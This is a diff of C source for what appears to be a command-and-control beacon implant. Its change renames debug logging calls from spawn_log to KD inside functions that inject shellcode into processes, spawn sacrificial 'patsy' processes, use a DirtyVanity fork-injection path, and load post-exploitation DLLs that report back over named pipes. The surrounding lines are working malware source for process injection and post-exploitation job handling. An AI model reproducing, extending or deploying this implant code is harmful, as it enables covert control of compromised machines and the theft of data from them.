@@ -20,7 +20,7 @@
 
 /* inject some shellcode... enclosed stuff is the shellcode y0 */
 void command_inject_pid(char * buffer, int length, BOOL x86) {
-	spawn_log("inject_pid: entry len=", (long)length);
+	KD("inject_pid: entry len=", (long)length);
 
 	HANDLE hProcess = NULL;
 	DWORD  pid;
@@ -79,22 +79,22 @@ void command_inject(char * buffer, int length, BOOL x86, BOOL ignoreToken) {
 
 	/* 4.12 DirtyVanity: clone ourselves instead of a patsy when configured */
 	if (procinj_execute_has(PI_EXEC_DIRTYVANITY)) {
-		spawn_log("inject: dirtyvanity fork", 0x7fffffff);
+		KD("inject: dirtyvanity fork", 0x7fffffff);
 		if (inject_dirtyvanity_forkrun(buffer, length, 0, NULL, 0)) {
 			token_guard_stop_maybe(ignoreToken);
 			return;
 		}
-		spawn_log("inject: dirtyvanity clone failed, patsy fallback", 0x7fffffff);
+		KD("inject: dirtyvanity clone failed, patsy fallback", 0x7fffffff);
 	}
 
 	/* spawn our process */
-	spawn_log("inject: calling spawn_patsy x86=", (long)x86);
+	KD("inject: calling spawn_patsy x86=", (long)x86);
 	if (!spawn_patsy(x86, ignoreToken, &si, &pi)) {
-		spawn_log("inject: spawn_patsy FAILED", 0x7fffffff);
+		KD("inject: spawn_patsy FAILED", 0x7fffffff);
 		token_guard_stop_maybe(ignoreToken);
 		return;
 	}
-	spawn_log("inject: spawn_patsy ok pid=", (long)pi.dwProcessId);
+	KD("inject: spawn_patsy ok pid=", (long)pi.dwProcessId);
 
 	/* timing shim (this is *required* for Win7/Win7 x64--or else we will get a error 8 with CreateRemoteThread) */
 	Sleep(100);
@@ -272,12 +272,12 @@ void command_job_spawn_logic(DWORD type, DWORD wait, DWORD offset, char * shellc
 	 * instead of a patsy - no pipe/job tracking on this path, the clone
 	 * beacon reports through its own channel */
 	if (procinj_execute_has(PI_EXEC_DIRTYVANITY)) {
-		spawn_log("jobspawn: dirtyvanity fork offset=", (long)offset);
+		KD("jobspawn: dirtyvanity fork offset=", (long)offset);
 		if (inject_dirtyvanity_forkrun(shellcode, slen, (int)offset, parameter, plen)) {
 			token_guard_stop_maybe(ignoreToken);
 			return;
 		}
-		spawn_log("jobspawn: dirtyvanity failed, patsy fallback", 0x7fffffff);
+		KD("jobspawn: dirtyvanity failed, patsy fallback", 0x7fffffff);
 	}
 
 	/* do our spawn logic, please! */
@@ -362,7 +362,7 @@ void command_job_spawn(char * buffer, int length, BOOL x86, BOOL ignoreToken) {
  * exactly the Postex Kit contract. Job registration still arrives as a
  * separate COMMAND_JOB_REGISTER(_MSGMODE) task like every other postex job. */
 void command_job_spawn_user(char * buffer, int length, BOOL x86) {
-	spawn_log("job_spawn_user: entry len=", (long)length);
+	KD("job_spawn_user: entry len=", (long)length);
 	datap   parser;
 	STARTUPINFO si;
 	PROCESS_INFORMATION pi;
@@ -461,7 +461,7 @@ void command_job_spawn_user(char * buffer, int length, BOOL x86) {
 					if (c == 0) break;
 					pname[scan] = c;
 				}
-				spawn_log("jsu: ctrl pipe inject2=", (long)pname);
+				KD("jsu: ctrl pipe inject2=", (long)pname);
 				/* C-36: carry the kit OUTPUT pipe name for follow-up reconnects */
 				{
 					char outname[64];
@@ -489,7 +489,7 @@ void command_job_spawn_user(char * buffer, int length, BOOL x86) {
 					Sleep(2000);
 					if (connect_pipe(pname, &ctrl_h)) {
 						pipe_track(ctrl_h, (DWORD)pid, CALLBACK_OUTPUT, desc, JOB_MODE_BYTE);
-						spawn_log("jsu: ctrl tracked inject2", 0x7fffffff);
+						KD("jsu: ctrl tracked inject2", 0x7fffffff);
 					}
 				}
 			}
@@ -512,14 +512,14 @@ void command_job_spawn_user(char * buffer, int length, BOOL x86) {
 		token_guard_stop_maybe(TRUE);
 		return;
 	}
-	spawn_log("jsu: patsy up pid=", (long)pi.dwProcessId);
+	KD("jsu: patsy up pid=", (long)pi.dwProcessId);
 
 	/* timing shim (required on Win7 or CreateRemoteThread fails with error 8) */
 	Sleep(100);
-	spawn_log("jsu: post-shim, calling ipl len=", (long)dllen);
+	KD("jsu: post-shim, calling ipl len=", (long)dllen);
 
 	inject_process_logic(&pi, pi.hProcess, pi.dwProcessId, dll, dllen, tOffset, parameter, plen);
-	spawn_log("jsu: ipl returned", 0x7fffffff);
+	KD("jsu: ipl returned", 0x7fffffff);
 
 	/* A2: connect to the kit DLL's CTRL pipe for bg follow-up routing.
 	 * The DLL creates its pipe server during DllMain (StartNamedPipeServer)
@@ -544,7 +544,7 @@ void command_job_spawn_user(char * buffer, int length, BOOL x86) {
 				if (c == 0) break;
 				pname[scan] = c;
 			}
-			spawn_log("jsu: ctrl pipe=", (long)pname);
+			KD("jsu: ctrl pipe=", (long)pname);
 			/* C-36: also grab the kit's OUTPUT pipe name from the postex
 			 * args blob (the only \.\pipe\ string there) and carry it in
 			 * the tracked description - command_job_data needs it to
@@ -575,10 +575,10 @@ void command_job_spawn_user(char * buffer, int length, BOOL x86) {
 				Sleep(2000);
 				if (connect_pipe(pname, &ctrl_h)) {
 					pipe_track(ctrl_h, pi.dwProcessId, CALLBACK_OUTPUT, desc, JOB_MODE_BYTE);
-					spawn_log("jsu: ctrl tracked", 0x7fffffff);
+					KD("jsu: ctrl tracked", 0x7fffffff);
 				}
 				else {
-					spawn_log("jsu: ctrl connect failed gle=", (long)GetLastError());
+					KD("jsu: ctrl connect failed gle=", (long)GetLastError());
 				}
 			}
 		}
